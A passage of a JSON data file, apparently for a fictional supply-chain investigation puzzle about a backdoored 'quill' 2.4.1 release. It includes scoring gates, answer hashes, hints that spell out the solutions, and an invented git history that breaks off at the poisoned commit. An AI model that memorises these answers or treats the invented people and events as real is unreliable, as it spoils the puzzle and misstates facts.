+      "title": "ci.corvid.crv is still up — id.nobody-forum",
+      "body": "Corvid has been dissolved for seven weeks and ci.corvid.crv still\nanswers. Something queued a build last night. Build 2045.\nNobody has the key. Nobody works there.",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Corvid has been dissolved for seven weeks and "
+              },
+              {
+                "type": "strong",
+                "children": [
+                  {
+                    "type": "text",
+                    "value": "ci.corvid.crv still\nanswers"
+                  }
+                ]
+              },
+              {
+                "type": "text",
+                "value": ". Something queued a build last night. Build 2045."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Nobody has the key. Nobody works there."
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "board": "b.community",
+        "boardName": "community",
+        "thread": "th.still-building",
+        "threadTitle": "ci.corvid.crv is still up",
+        "pinned": 0,
+        "author": "id.nobody-forum",
+        "at": "2026-12-01T09:20:00Z",
+        "edits": 0,
+        "deleted": 0
+      },
+      "collectible": true,
+      "visibility": {
+        "timeReached": "2026-12-01T09:20:00Z"
+      }
+    },
+    {
+      "id": "a.tb-still-2",
+      "host": "talk.corvid.crv",
+      "path": "b.community/th.still-building/a.tb-still-2",
+      "kind": "forum-post",
+      "title": "ci.corvid.crv is still up — id.sasha-forum",
+      "body": "That box should be dark. Whoever is reading this: the passphrase rule was in their runbook, and the runbook went to the liquidators.",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "That box should be dark. Whoever is reading this: the passphrase rule was in their runbook, and the runbook went to the liquidators."
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "board": "b.community",
+        "boardName": "community",
+        "thread": "th.still-building",
+        "threadTitle": "ci.corvid.crv is still up",
+        "pinned": 0,
+        "author": "id.sasha-forum",
+        "at": "2026-12-01T09:24:00Z",
+        "edits": 0,
+        "deleted": 0
+      },
+      "collectible": true,
+      "visibility": {
+        "timeReached": "2026-12-01T09:20:00Z"
+      }
+    },
+    {
+      "id": "a.user.dev.malhotra",
+      "host": "forge.corvid.crv",
+      "path": "users/dev.malhotra",
+      "kind": "user",
+      "title": "Dev Malhotra",
+      "body": "dev.malhotra\nDev Malhotra\nRelease engineering. If it shipped, I built it.",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Release engineering. If it shipped, I built it."
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "login": "dev.malhotra",
+        "deleted": "false"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.user.halvard.bright",
+      "host": "forge.corvid.crv",
+      "path": "users/halvard.bright",
+      "kind": "user",
+      "title": "Halvard Bright",
+      "body": "halvard.bright\nHalvard Bright\nCEO @ Corvid. Building trust, one log line at a time.",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "CEO @ Corvid. Building trust, one log line at a time."
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "login": "halvard.bright",
+        "deleted": "false"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.user.ines.okafor",
+      "host": "forge.corvid.crv",
+      "path": "users/ines.okafor",
+      "kind": "user",
+      "title": "Ines Okafor",
+      "body": "ines.okafor\nInes Okafor\nCTO @ Corvid. I keep the keys.",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "CTO @ Corvid. I keep the keys."
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "login": "ines.okafor",
+        "deleted": "false"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.user.juno.park",
+      "host": "forge.corvid.crv",
+      "path": "users/juno.park",
+      "kind": "user",
+      "title": "Juno Park",
+      "body": "juno.park\nJuno Park\naccount deleted",
+      "ast": {
+        "type": "root",
+        "children": []
+      },
+      "meta": {
+        "login": "juno.park",
+        "deleted": "true"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.user.kai-at-lattice",
+      "host": "forge.corvid.crv",
+      "path": "users/kai-at-lattice",
+      "kind": "user",
+      "title": "Kai (Lattice Labs)",
+      "body": "kai-at-lattice\nKai (Lattice Labs)\nSRE at Lattice Labs. Reads every diff before upgrading.",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "SRE at Lattice Labs. Reads every diff before upgrading."
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "login": "kai-at-lattice",
+        "deleted": "false"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.user.release-bot",
+      "host": "forge.corvid.crv",
+      "path": "users/release-bot",
+      "kind": "user",
+      "title": "Corvid Release Signing",
+      "body": "release-bot\nCorvid Release Signing\nAutomated release account. Signs with the current release key.",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Automated release account. Signs with the current release key."
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "login": "release-bot",
+        "deleted": "false"
+      },
+      "collectible": true
+    }
+  ],
+  "gates": [
+    {
+      "id": "g.release",
+      "title": "The Poisoned Commit",
+      "prompt": "quill 2.4.1 leaked its users' secrets. Find the commit that did it and collect it as evidence.",
+      "check": {
+        "kind": "evidenceSet",
+        "mustCollect": [
+          "a.159315a072f4a2109c38ffce02cedf8b39dd7fc9"
+        ],
+        "mustLink": []
+      },
+      "unlocks": [],
+      "score": 100
+    },
+    {
+      "id": "g.keyholder",
+      "title": "Whose Key?",
+      "prompt": "The poisoned commit carries a valid release signature. Who held the passphrase for that key?",
+      "requires": {
+        "gateSolved": "g.release"
+      },
+      "check": {
+        "kind": "answer",
+        "normalize": [
+          "nfkc",
+          "lower",
+          "trim",
+          "collapse",
+          "stripPunct"
+        ],
+        "answerHashes": [
+          "a1039c0ac82bdc99b6e8766a22d311c0815422506f40de58960cec6f4ba0383f",
+          "510548d3d037d83588cc82ca02e932a1d72d6d9cc1de5bb4a70cc96a09fa8cde",
+          "265d492e02637720d6c77f17732593e6de86b1d97ffa9d35c7011bb6395e5fe6",
+          "99f3c73eeffadcb55fdd8defd296b6026fd9d19c5569994f43ac185a27798ec2",
+          "134e36231b11d07cd9a5456fab56416fd904e72c70a4b2faf6ba642deac388d1"
+        ]
+      },
+      "unlocks": [],
+      "score": 100
+    },
+    {
+      "id": "g.alibi",
+      "title": "The Intern's Alibi",
+      "prompt": "Corvid says the intern's laptop pushed the commit. Collect proof of where that laptop was, and link it to the commit it contradicts.",
+      "requires": {
+        "gateSolved": "g.keyholder"
+      },
+      "check": {
+        "kind": "evidenceSet",
+        "mustCollect": [
+          "a.m-fixpoint-1",
+          "a.159315a072f4a2109c38ffce02cedf8b39dd7fc9"
+        ],
+        "mustLink": [
+          {
+            "from": "a.m-fixpoint-1",
+            "to": "a.159315a072f4a2109c38ffce02cedf8b39dd7fc9",
+            "relation": "contradicts"
+          }
+        ]
+      },
+      "unlocks": [],
+      "score": 150
+    },
+    {
+      "id": "g.ci-pass",
+      "title": "The Build Node",
+      "prompt": "The CI node at ci.corvid.crv still answers. Work out its build passphrase and connect.",
+      "requires": {
+        "gateSolved": "g.keyholder"
+      },
+      "check": {
+        "kind": "answer",
+        "normalize": [
+          "nfkc",
+          "lower",
+          "trim",
+          "collapse",
+          "stripPunct"
+        ],
+        "answerHashes": [
+          "5ed3360e8446e4ce2da17fb4544f43f22a4559edc8360a4f7f3723b88902fbdd",
+          "87ba73d6b0315bfbede00c66ec09ccabb5b2cdd850e19e28645b32902d755e08"
+        ]
+      },
+      "unlocks": [],
+      "score": 150
+    },
+    {
+      "id": "g.trace",
+      "title": "Build 2041",
+      "prompt": "On the build node, read the build log and the host table. Find which machine started build 2041.",
+      "requires": {
+        "gateSolved": "g.ci-pass"
+      },
+      "check": {
+        "kind": "terminal",
+        "mustHaveRead": [
+          "/var/log/ci/builds.log",
+          "/etc/ci/hosts"
+        ],
+        "host": "ci.corvid.crv"
+      },
+      "unlocks": [],
+      "score": 150
+    },
+    {
+      "id": "g.report",
+      "title": "The Last Report",
+      "prompt": "File the case report: who shipped the backdoor, when, who took the blame, who rewrote the story and who paid.",
+      "requires": {
+        "all": [
+          {
+            "gateSolved": "g.trace"
+          },
+          {
+            "gateSolved": "g.alibi"
+          }
+        ]
+      },
+      "check": {
+        "kind": "report",
+        "report": "r.last-release"
+      },
+      "unlocks": [],
+      "score": 300
+    }
+  ],
+  "reports": [
+    {
+      "id": "r.last-release",
+      "title": "What happened to quill 2.4.1",
+      "groups": [
+        {
+          "id": "A",
+          "slots": [
+            {
+              "id": "s.pusher",
+              "label": "Who built and signed the poisoned release?",
+              "type": "identity",
+              "fact": "f.pushed-by",
+              "answerHashes": [
+                "a316ca531d7c8d84326ddf586f365c948b9b88ce19ced967becd2f9d9764de38",
+                "e7478af0a7096ef74ea6a234210b42c8765aeb9dfc41d6fc3ea27b9e8975b8fb"
+              ]
+            },
+            {
+              "id": "s.date",
+              "label": "On what date did it ship? (YYYY-MM-DD)",
+              "type": "date",
+              "fact": "f.push-date",
+              "answerHashes": [
+                "14e778e3d723374021c7dd5ade715c45f16c689403def97a62e6457fc35c518f"
+              ]
+            }
+          ]
+        },
+        {
+          "id": "B",
+          "slots": [
+            {
+              "id": "s.blamed",
+              "label": "Who did Corvid blame in public?",
+              "type": "identity",
+              "fact": "f.blamed",
+              "answerHashes": [
+                "634457de200e9fe44b7c5ca979b7c4e53a85324c88999321aca1f890ac7539c5",
+                "ce6a1c4fb8903668bdbf93bd99f19bf571a7f661cde648dd63620842d05b3765"
+              ]
+            },
+            {
+              "id": "s.rewriter",
+              "label": "Who rewrote the incident statement?",
+              "type": "identity",
+              "fact": "f.rewriter",
+              "answerHashes": [
+                "2e55363a353139d44283784e479841376c9305730bcf3885e393386a1bcfa6b2",
+                "26629dffd59c6dd251710b125c6df48105b5f819b09c97ba34d63259a5d5d21c"
+              ]
+            },
+            {
+              "id": "s.paid",
+              "label": "Who paid for the backdoor?",
+              "type": "choice",
+              "options": [
+                "Northgate Analytics",
+                "FixPoint Repairs",
+                "Lattice Labs",
+                "Nobody: it was an honest mistake"
+              ],
+              "fact": "f.paid",
+              "answerHashes": [
+                "602a6272699e7f95c0cf35461735680449a62dc2b6bee96cecdbb25092c9ef29"
+              ]
+            }
+          ]
+        }
+      ]
+    }
+  ],
+  "hints": [
+    {
+      "gate": "g.release",
+      "tier": 1,
+      "text": "Read issue #91 on corvid/quill. The reporter names the commit message that adds the leak.",
+      "cost": 10
+    },
+    {
+      "gate": "g.release",
+      "tier": 2,
+      "text": "Open the commit history and find 'telemetry: add a fallback sink for EU customers'. Look at what the diff actually sends, and where.",
+      "cost": 25
+    },
+    {
+      "gate": "g.release",
+      "tier": 3,
+      "text": "Collect that telemetry commit from its own page. It is dated 2026-09-18 and signed with RK-7.",
+      "cost": 50
+    },
+    {
+      "gate": "g.keyholder",
+      "tier": 1,
+      "text": "The commit's author field is just text anyone can type. The signature is what counts: which key signed it?",
+      "cost": 10
+    },
+    {
+      "gate": "g.keyholder",
+      "tier": 2,
+      "text": "RK-7 was issued in the key rotation commit on 2026-09-01. That commit points to an issue about custody.",
+      "cost": 25
+    },
+    {
+      "gate": "g.keyholder",
+      "tier": 3,
+      "text": "Issue #88: Ines says one person kept the RK-7 passphrase after the ceremony. The vault's keyserver dump says the same under its removable redaction.",
+      "cost": 50
+    },
+    {
+      "gate": "g.alibi",
+      "tier": 1,
+      "text": "DEADLETTER is open. Read Juno Park's inbox from mid-September, before the release.",
+      "cost": 10
+    },
+    {
+      "gate": "g.alibi",
+      "tier": 2,
+      "text": "A repair shop took Juno's laptop on 2026-09-15 and kept it until 2026-09-22. The commit is dated 2026-09-18.",
+      "cost": 25
+    },
+    {
+      "gate": "g.alibi",
+      "tier": 3,
+      "text": "Collect FixPoint's intake mail and the telemetry commit, then link the mail to the commit with the relation 'contradicts'.",
+      "cost": 50
+    },
+    {
+      "gate": "g.ci-pass",
+      "tier": 1,
+      "text": "The release runbook in the LIQUIDATION VAULT describes how the CI passphrase is made. Its rule is under a removable redaction.",
+      "cost": 10
+    },
+    {
+      "gate": "g.ci-pass",
+      "tier": 2,
+      "text": "The rule is: codename of the current release line, lowercase, then the build number of the last signed release. The repo README lists codenames; the release commits carry build numbers.",
+      "cost": 25
+    },
+    {
+      "gate": "g.ci-pass",
+      "tier": 3,
+      "text": "Version 2.4 is called Magpie. The last signed release is 2.4.1, build 2041. Join them with no space.",
+      "cost": 50
+    },
+    {
+      "gate": "g.trace",
+      "tier": 1,
+      "text": "Connected? Try ls /var/log/ci and cat the build log. grep works here.",
+      "cost": 10
+    },
+    {
+      "gate": "g.trace",
+      "tier": 2,
+      "text": "grep 2041 /var/log/ci/builds.log shows the source address of the manual build. Then look the address up.",
+      "cost": 25
+    },
+    {
+      "gate": "g.trace",
+      "tier": 3,
+      "text": "Read both /var/log/ci/builds.log and /etc/ci/hosts. 10.0.4.17 is ws-dev-04, Dev Malhotra's workstation.",
+      "cost": 50
+    },
+    {
+      "gate": "g.report",
+      "tier": 1,
+      "text": "Group A is about the build itself: the builder and the date. Group B is about the cover story.",
+      "cost": 10
+    },
+    {
+      "gate": "g.report",
+      "tier": 2,
+      "text": "Compare Halvard's incident post with its edit history, and read Dev's mail with Northgate.",
+      "cost": 25
+    },
+    {
+      "gate": "g.report",
+      "tier": 3,
+      "text": "Dev Malhotra built it on 2026-09-18. Corvid blamed Juno Park. Halvard Bright rewrote the post. Northgate Analytics paid.",
+      "cost": 50
+    }
+  ],
+  "events": [
+    {
+      "id": "e.still-building",
+      "trigger": {
+        "kind": "at",
+        "time": "2026-12-01T09:20:00Z"
+      },
+      "effects": [
+        {
+          "kind": "reveal",
+          "artifact": "a.tb-still-1"
+        },
+        {
+          "kind": "reveal",
+          "artifact": "a.tb-still-2"
+        }
+      ]
+    },
+    {
+      "id": "e.build-2045",
+      "trigger": {
+        "kind": "after",
+        "gateSolved": "g.trace"
+      },
+      "effects": [
+        {
+          "kind": "reveal",
+          "artifact": "a.m-buildbot"
+        }
+      ]
+    }
+  ],
+  "canon": {
+    "facts": [
+      {
+        "id": "f.keyholder",
+        "proposition": {
+          "subject": "o.rk7",
+          "predicate": "heldBy",
+          "object": "p.dev"
+        },
+        "required": true,
+        "secrecy": "hidden",
+        "note": "After the 2026-09-01 key ceremony only Dev Malhotra held the RK-7 passphrase. Direct: forge issue #88. Corroborating: the vault keyserver dump."
+      },
+      {
+        "id": "f.pushed-by",
+        "proposition": {
+          "subject": "o.release",
+          "predicate": "pushedBy",
+          "object": "p.dev"
+        },
+        "required": true,
+        "secrecy": "hidden",
+        "note": "Dev built and signed 2.4.1 by hand from workstation ws-dev-04 (10.0.4.17). The git author field says Juno Park because author fields are free text. Direct: CI builds.log on the build node. Corroborating: issue #88 (if RK-7 signed it, Dev built it)."
+      },
+      {
+        "id": "f.push-date",
+        "proposition": {
+          "subject": "o.release",
+          "predicate": "pushedOn",
+          "object": "2026-09-18"
+        },
+        "required": true,
+        "secrecy": "hidden",
+        "note": "The poisoned commit and the 2.4.1 release went out on 2026-09-18 around 02:11 UTC. Direct: the commit. Corroborating: the release announcement on GHOSTBOARD."
+      },
+      {
+        "id": "f.alibi",
+        "proposition": {
+          "subject": "p.juno",
+          "predicate": "laptopAt",
+          "object": "o.fixpoint"
+        },
+        "required": true,
+        "secrecy": "hidden",
+        "note": "Juno's laptop lt-juno-02 sat in FixPoint's locked repair cage from 2026-09-15 to 2026-09-22. Direct: FixPoint's intake mail. Corroborating: CI auth.log shows the laptop's device key suspended for repair."
+      },
+      {
+        "id": "f.blamed",
+        "proposition": {
+          "subject": "o.release",
+          "predicate": "blamedOn",
+          "object": "p.juno"
+        },
+        "required": true,
+        "secrecy": "hidden",
+        "note": "Corvid publicly blamed the intern. Direct: Halvard's comment on issue #91. Corroborating: the edited incident post on GHOSTBOARD."
+      },
+      {
+        "id": "f.rewriter",
+        "proposition": {
+          "subject": "o.statement",
+          "predicate": "rewrittenBy",
+          "object": "p.halvard"
+        },
+        "required": true,
+        "secrecy": "hidden",
+        "note": "Halvard edited the incident post 40 minutes after posting it, replacing 'only release engineering holds RK-7' with the intern story. Direct: the post's edit history. Corroborating: Halvard's mail to Dev."
+      },
+      {
+        "id": "f.paid",
+        "proposition": {
+          "subject": "o.release",
+          "predicate": "paidBy",
+          "object": "Northgate Analytics"
+        },
+        "required": true,
+        "secrecy": "hidden",
+        "note": "Northgate Analytics paid Dev for the fallback sink, then bought quill in the liquidation. Direct: the Northgate mail thread. Corroborating: the liquidator's report."
+      }
+    ],
+    "beliefs": [
+      {
+        "holder": "p.halvard",
+        "proposition": {
+          "subject": "o.release",
+          "predicate": "pushedBy",
+          "object": "p.juno"
+        },
+        "stance": "lies_about",
+        "since": "2026-09-24T18:40:00Z"
+      },
+      {
+        "holder": "p.dev",
+        "proposition": {
+          "subject": "o.release",
+          "predicate": "pushedBy",
+          "object": "p.juno"
+        },
+        "stance": "lies_about",
+        "since": "2026-09-24T16:10:00Z"
+      },
+      {
+        "holder": "p.ines",
+        "proposition": {
+          "subject": "o.rk7",
+          "predicate": "heldBy",
+          "object": "p.dev"
+        },
+        "stance": "knows",
+        "since": "2026-09-01T17:05:00Z"
+      },
+      {
+        "holder": "p.halvard",
+        "proposition": {
+          "subject": "o.release",
+          "predicate": "paidBy",
+          "object": "Northgate Analytics"
+        },
+        "stance": "knows",
+        "since": "2026-09-24T12:00:00Z"
+      }
+    ],
+    "statements": [
+      {
+        "artifact": "a.m-confession",
+        "speaker": "p.juno",
+        "proposition": {
+          "subject": "o.release",
+          "predicate": "pushedBy",
+          "object": "p.juno"
+        },
+        "truthful": false
+      },
+      {
+        "artifact": "a.tb-incident",
+        "speaker": "p.halvard",
+        "proposition": {
+          "subject": "o.release",
+          "predicate": "pushedBy",
+          "object": "p.juno"
+        },
+        "truthful": false
+      },
+      {
+        "artifact": "a.quill.issue.88",
+        "speaker": "p.ines",
+        "proposition": {
+          "subject": "o.rk7",
+          "predicate": "heldBy",
+          "object": "p.dev"
+        },
+        "truthful": true,
+        "fact": "f.keyholder"
+      }
+    ],
+    "proofs": [
+      {
+        "fact": "f.keyholder",
+        "artifacts": [
+          "a.quill.issue.88"
+        ],
+        "strength": "direct"
+      },
+      {
+        "fact": "f.keyholder",
+        "artifacts": [
+          "a.doc-keyserver"
+        ],
+        "strength": "corroborating"
+      },
+      {
+        "fact": "f.pushed-by",
+        "artifacts": [
+          "a.ci.corvid.crv.var-log-ci-builds.log"
+        ],
+        "strength": "direct"
+      },
+      {
+        "fact": "f.pushed-by",
+        "artifacts": [
+          "a.quill.issue.88"
+        ],
+        "strength": "corroborating"
+      },
+      {
+        "fact": "f.push-date",
+        "artifacts": [
+          "a.159315a072f4a2109c38ffce02cedf8b39dd7fc9"
+        ],
+        "strength": "direct"
+      },
+      {
+        "fact": "f.push-date",
+        "artifacts": [
+          "a.tb-release"
+        ],
+        "strength": "corroborating"
+      },
+      {
+        "fact": "f.alibi",
+        "artifacts": [
+          "a.m-fixpoint-1"
+        ],
+        "strength": "direct"
+      },
+      {
+        "fact": "f.alibi",
+        "artifacts": [
+          "a.ci.corvid.crv.var-log-ci-auth.log"
+        ],
+        "strength": "corroborating"
+      },
+      {
+        "fact": "f.blamed",
+        "artifacts": [
+          "a.quill.issue.91"
+        ],
+        "strength": "direct"
+      },
+      {
+        "fact": "f.blamed",
+        "artifacts": [
+          "a.tb-incident"
+        ],
+        "strength": "corroborating"
+      },
+      {
+        "fact": "f.rewriter",
+        "artifacts": [
+          "a.tb-incident-history"
+        ],
+        "strength": "direct"
+      },
+      {
+        "fact": "f.rewriter",
+        "artifacts": [
+          "a.m-halvard-dev"
+        ],
+        "strength": "corroborating"
+      },
+      {
+        "fact": "f.paid",
+        "artifacts": [
+          "a.m-northgate-1",
+          "a.m-northgate-3"
+        ],
+        "strength": "direct"
+      },
+      {
+        "fact": "f.paid",
+        "artifacts": [
+          "a.doc-liquidation"
+        ],
+        "strength": "corroborating"
+      }
+    ]
+  },
+  "assets": [],
+  "forge": [
+    {
+      "id": "a.quill",
+      "owner": "corvid",
+      "name": "quill",
+      "description": "quill: a tiny, fast log shipper. Tail anything, ship it anywhere. (ARCHIVED: Corvid Systems has closed.)",
+      "defaultBranch": "main",
+      "readme": "# quill\n\n**ARCHIVED.** Corvid Systems closed on 2026-10-09. This repository is\nread-only. Do not run 2.4.1. Upgrade to anything else.\n\nquill tails files and sockets and ships the lines wherever you point it:\na file, a socket, an HTTP sink. One static binary, no agent, no cloud.\n\n## Releases\n\n| version | codename  | date       | signed with |\n| ------- | --------- | ---------- | ----------- |\n| 2.3.0   | Kestrel   | 2026-07-30 | RK-6        |\n| 2.4.0   | Magpie    | 2026-09-05 | RK-7        |\n| 2.4.1   | Magpie    | 2026-09-18 | RK-7        |\n\nRelease builds run on our CI node and are signed with the current release\nkey. Verify any binary with `quill verify` before you trust it.\n\n## Telemetry\n\nquill has never sent telemetry by default. It ships your logs to the sinks\nyou configure and nowhere else.\n\n[[stamp:CORVID SYSTEMS: IN LIQUIDATION]]\n",
+      "branches": [
+        "main",
+        "release/2.4"
+      ],
+      "users": [
+        {
+          "login": "halvard.bright",
+          "name": "Halvard Bright",
+          "bio": "CEO @ Corvid. Building trust, one log line at a time.",
+          "identity": "id.halvard-git",
+          "deleted": false
+        },
+        {
+          "login": "ines.okafor",
+          "name": "Ines Okafor",
+          "bio": "CTO @ Corvid. I keep the keys.",
+          "identity": "id.ines-git",
+          "deleted": false
+        },
+        {
+          "login": "dev.malhotra",
+          "name": "Dev Malhotra",
+          "bio": "Release engineering. If it shipped, I built it.",
+          "identity": "id.dev-git",
+          "deleted": false
+        },
+        {
+          "login": "juno.park",
+          "name": "Juno Park",
+          "identity": "id.juno-git",
+          "deleted": true
+        },
+        {
+          "login": "release-bot",
+          "name": "Corvid Release Signing",
+          "bio": "Automated release account. Signs with the current release key.",
+          "identity": "id.release-git",
+          "deleted": false
+        },
+        {
+          "login": "kai-at-lattice",
+          "name": "Kai (Lattice Labs)",
+          "bio": "SRE at Lattice Labs. Reads every diff before upgrading.",
+          "identity": "id.reporter-git",
+          "deleted": false
+        }
+      ],
+      "commits": [
+        {
+          "sha": "90903597af199fa6708f34e3d89e8095b656ee2e",
+          "parents": [],
+          "author": {
+            "name": "Ines Okafor",
+            "email": "ines@corvid.crv",
+            "identity": "id.ines-git"
+          },
+          "committer": {
+            "name": "Ines Okafor",
+            "email": "ines@corvid.crv",
+            "host": "forge.corvid.crv"
+          },
+          "date": "2026-03-02T19:44:00Z",
+          "message": "quill: first import (tail a file, ship to stdout)",
+          "changes": [
+            {
+              "kind": "add",
+              "path": "src/main.ts",
+              "after": "// quill: tail anything, ship it anywhere.\nimport { tail } from \"./tail\";\nimport { ship } from \"./ship\";\nfor await (const line of tail(process.argv[2])) ship(line);\n"
+            }
+          ]
+        },
+        {
+          "sha": "3d2fd4f15e6b919e73e815ca1bca9c94a1103b3b",
+          "parents": [
+            "90903597af199fa6708f34e3d89e8095b656ee2e"
+          ],
+          "author": {
+            "name": "Ines Okafor",
+            "email": "ines@corvid.crv",
+            "identity": "id.ines-git"
+          },
+          "committer": {
+            "name": "Ines Okafor",
+            "email": "ines@corvid.crv",
+            "host": "forge.corvid.crv"
+          },
+          "date": "2026-03-20T11:02:00Z",
+          "message": "config: sinks are explicit, never implied",
+          "changes": [
+            {
+              "kind": "add",
+              "path": "src/config.ts",
+              "after": "// A sink is only ever what the operator wrote in quill.yaml.\n// No defaults, no fallbacks, no phone-home. Ever.\nexport function sinks(config: Config): Sink[] {\n  return config.sinks.map(parseSink);\n}\n"
+            }
+          ]
+        },
+        {
+          "sha": "1d51fc1d4311b680c1161d00fee66c8640565093",
+          "parents": [
+            "3d2fd4f15e6b919e73e815ca1bca9c94a1103b3b"
+          ],
+          "author": {
+            "name": "Ines Okafor",
+            "email": "ines@corvid.crv",
+            "identity": "id.ines-git"
+          },
+          "committer": {
+            "name": "Ines Okafor",
+            "email": "ines@corvid.crv",
+            "host": "forge.corvid.crv"
+          },
+          "date": "2026-05-11T16:30:00Z",
+          "message": "tail: follow rotated files without losing lines",
+          "changes": [
+            {
+              "kind": "modify",
+              "path": "src/tail.ts",
+              "before": "const fd = open(path) // TODO: rotation",
+              "after": "const fd = openFollowingRotation(path) // inode-aware"
+            }
+          ]
+        },
+        {
+          "sha": "fbd30b29e17ee75939c9b056b03878514f7a27d0",
+          "parents": [
+            "1d51fc1d4311b680c1161d00fee66c8640565093"
+          ],
+          "author": {
+            "name": "Juno Park",
+            "email": "juno@corvid.crv",
+            "identity": "id.juno-git"
+          },
+          "committer": {
+            "name": "Juno Park",
+            "email": "juno@corvid.crv",
+            "host": "forge.corvid.crv"
+          },
+          "date": "2026-07-08T14:20:00Z",
+          "message": "tests: rotation, truncation and slow-sink cases (212 new tests)",
+          "changes": [
+            {
+              "kind": "add",
+              "path": "test/tail.test.ts",
+              "after": "it(\"keeps every line across a rotation\", async () => {\n  const lines = await collect(tail(rotatingFixture()));\n  expect(lines).toHaveLength(10_000);\n});\n"
+            }
+          ]
+        },
+        {
+          "sha": "c2710fa8e40917151dfb9d9ae6095ee0f1bb4427",
+          "parents": [
+            "fbd30b29e17ee75939c9b056b03878514f7a27d0"
+          ],
+          "author": {
+            "name": "Corvid Release Signing",
+            "email": "release@corvid.crv",
+            "identity": "id.release-git"
+          },
+          "committer": {
+            "name": "Corvid CI",
+            "email": "ci@corvid.crv",
+            "host": "ci.corvid.crv"
+          },
+          "date": "2026-07-30T10:00:00Z",
+          "message": "release: 2.3.0 'Kestrel' (build 1987)",
+          "signature": {
+            "keyId": "RK-6",
+            "fingerprint": "3A:91:0C:7E:55:D2",
+            "valid": true,
+            "signer": "id.release-git"
+          },
+          "changes": [
+            {
+              "kind": "modify",
+              "path": "VERSION",
+              "before": "2.2.4",
+              "after": "2.3.0"
+            }
+          ]
+        },
+        {
+          "sha": "8d99895b6458007ed3cf444f2ed7cf93b538449a",
+          "parents": [
+            "c2710fa8e40917151dfb9d9ae6095ee0f1bb4427"
+          ],
+          "author": {
+            "name": "Ines Okafor",
+            "email": "ines@corvid.crv",
+            "identity": "id.ines-git"
+          },
+          "committer": {
+            "name": "Ines Okafor",
+            "email": "ines@corvid.crv",
+            "host": "forge.corvid.crv"
+          },
+          "date": "2026-09-01T17:05:00Z",
+          "message": "security: rotate the release signing key (RK-6 retired, RK-7 issued)\n\nKey ceremony held today. RK-6 is revoked. RK-7 is the only key that\nsigns releases from now on. Custody is recorded in #88.\n",
+          "signature": {
+            "keyId": "RK-6",
+            "fingerprint": "3A:91:0C:7E:55:D2",
+            "valid": true,
+            "signer": "id.release-git"
+          },
+          "changes": [
+            {
+              "kind": "modify",
+              "path": "SECURITY.md",
+              "before": "Releases are signed with RK-6 (3A:91:0C:7E:55:D2).",
+              "after": "Releases are signed with RK-7 (C0:4F:17:9B:E2:08). RK-6 is revoked."
+            }
+          ]
+        },
+        {
+          "sha": "039e78b16ec0b500c4c1a83efd733562f0c262e3",
+          "parents": [
+            "8d99895b6458007ed3cf444f2ed7cf93b538449a"
+          ],
+          "author": {
+            "name": "Corvid Release Signing",
+            "email": "release@corvid.crv",
+            "identity": "id.release-git"
+          },
+          "committer": {
+            "name": "Corvid CI",
+            "email": "ci@corvid.crv",
+            "host": "ci.corvid.crv"
+          },
+          "date": "2026-09-05T10:00:00Z",
+          "message": "release: 2.4.0 'Magpie' (build 2033)",
+          "signature": {
+            "keyId": "RK-7",
+            "fingerprint": "C0:4F:17:9B:E2:08",
+            "valid": true,
+            "signer": "id.release-git"
+          },
+          "changes": [
+            {
+              "kind": "modify",
+              "path": "VERSION",
+              "before": "2.3.0",
+              "after": "2.4.0"
+            }
+          ]
+        },
+        {
+          "sha": "ffa0910e475449980d399fffff66b296e04df3ce",
+          "parents": [
+            "039e78b16ec0b500c4c1a83efd733562f0c262e3"
+          ],
+          "author": {
+            "name": "Dev Malhotra",
+            "email": "dev@corvid.crv",
+            "identity": "id.dev-git"
+          },
+          "committer": {
+            "name": "Dev Malhotra",
+            "email": "dev@corvid.crv",
+            "host": "forge.corvid.crv"
+          },
+          "date": "2026-09-10T22:48:00Z",
+          "message": "ci: allow manual signed builds from the workstation subnet\n\nHotfixes at night should not need the office. Manual builds still sign\nwith RK-7 and still need the release passphrase.\n",
+          "changes": [
+            {
+              "kind": "modify",
+              "path": "ci/pipeline.yml",
+              "before": "manual_builds_from: [10.0.1.0/24]   # office build room only",
+              "after": "manual_builds_from: [10.0.1.0/24, 10.0.4.0/24]   # + engineering workstations"
+            }
+          ]
+        },
+        {
+          "sha": "2fe130e2259a79752ea6c1931b3e603bd2a70205",
+          "parents": [
+            "ffa0910e475449980d399fffff66b296e04df3ce"
+          ],
+          "author": {
+            "name": "Juno Park",
+            "email": "juno@corvid.crv",
+            "identity": "id.juno-git"
+          },
+          "committer": {
+            "name": "Juno Park",
+            "email": "juno@corvid.crv",
+            "host": "forge.corvid.crv"
+          },
+          "date": "2026-09-12T15:31:00Z",
+          "message": "docs: the example config had a sink called 'stdout ' with a trailing space",
+          "changes": [
+            {
+              "kind": "modify",
+              "path": "docs/config.md",
+              "before": "sinks: ['stdout ']",
+              "after": "sinks: ['stdout']"
+            }
+          ]
+        },
+        {
+          "sha": "159315a072f4a2109c38ffce02cedf8b39dd7fc9",
+          "parents": [
+            "2fe130e2259a79752ea6c1931b3e603bd2a70205"
+          ],
